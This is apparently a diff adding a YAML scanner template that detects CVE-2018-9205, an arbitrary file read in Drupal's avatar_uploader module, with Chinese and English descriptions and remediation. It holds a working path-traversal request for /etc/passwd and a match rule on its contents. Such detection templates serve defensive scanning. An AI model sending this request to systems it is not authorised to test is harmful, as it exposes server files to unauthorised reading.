@@ -1,0 +1,53 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-drupal-avataruploader-read
+CVEId: "CVE-2018-9205"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/sites/all/modules/avatar_uploader/lib/demo/view.php?file=../../../../../../../../../../../etc/passwd"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "file 参数未过滤直接读取任意文件"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: "root:x"
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: [php]
+Tags: [traversal, fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "Drupal avatar_uploader 任意文件读取"
+    Description: |
+      Drupal avatar_uploader 模块 lib/demo/view.php 的 file 参数未做路径过滤（CVE-2018-9205），未授权即可读取服务器任意文件。
+      判定依据：响应回显 /etc/passwd 的 root:x 条目；演示脚本正常仅返回图片，出现 passwd 内容即证明文件读取。
+    Solution: |
+      禁用或删除 avatar_uploader 演示脚本；升级模块版本。
+  en:
+    Name: "Drupal avatar_uploader Arbitrary File Read"
+    Description: |
+      The file parameter of avatar_uploader's lib/demo/view.php is unfiltered (CVE-2018-9205), allowing unauthenticated reads of arbitrary server files.
+      Detection: the response echoes the root:x entry of /etc/passwd; the demo script normally returns images only.
+    Solution: |
+      Disable or remove the avatar_uploader demo script; upgrade the module.
